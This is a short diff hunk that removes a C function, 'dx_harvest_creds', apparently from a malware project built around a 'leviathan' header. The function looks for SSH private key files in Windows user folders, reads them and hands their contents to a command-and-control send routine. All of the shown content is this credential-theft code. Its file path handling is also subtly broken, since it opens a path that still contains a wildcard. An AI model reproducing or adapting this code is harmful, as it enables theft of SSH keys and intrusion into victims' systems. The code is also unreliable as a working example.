@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void dx_harvest_creds(void){WIN32_FIND_DATAA fd;HANDLE hf=FindFirstFileA("C:\\Users\\*\\.ssh\\id_rsa",&fd);if(hf!=INVALID_HANDLE_VALUE){do{char p[MAX_PATH];snprintf(p,MAX_PATH,"C:\\Users\\*\\.ssh\\%s",fd.cFileName);HANDLE h=CreateFileA(p,GENERIC_READ,FILE_SHARE_READ,0,OPEN_EXISTING,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD sz=GetFileSize(h,0);u8*d=(u8*)HeapAlloc(GetProcessHeap(),0,sz);DWORD rd;ReadFile(h,d,sz,&rd,0);lv_c2_send(d,rd);HeapFree(GetProcessHeap(),0,d);CloseHandle(h);}}while(FindNextFileA(hf,&fd));FindClose(hf);}}
